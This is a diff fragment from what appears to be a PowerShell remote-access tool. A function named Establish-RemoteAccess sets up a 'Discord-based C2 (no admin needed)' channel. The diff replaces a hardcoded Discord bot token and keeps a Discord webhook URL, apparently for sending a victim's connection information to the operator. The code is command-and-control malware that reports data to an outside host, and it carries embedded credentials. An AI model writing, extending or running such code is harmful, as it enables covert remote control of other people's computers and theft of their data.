@@ -129,7 +129,7 @@ function Establish-RemoteAccess {
     
     # Option 2: Discord-based C2 (no admin needed)
     try {
-        $token = "MTQ3MTU5NTc0OTUxNDE1NDA2NQ.GTlIYD.N-NnrMk-7psP9sB-U3aOQo4x8tAwSmIpqM3rZk"
+        $token = "MTQ3MTU5NTc0OTUxNDE1NDA2NQ.GFll-r.sucVV61axA5TOnVbw56WXKJuXahPzZlegPNZHE"
         $webhook = "https://discord.com/api/webhooks/1471567289185730601/TQOOZScGIo__svqodCRFBjXETng5RI0IP_txJTU5a8OAqe_L9PPEOF3kO_b6U-V_Btat"
         
         # Send initial connection info
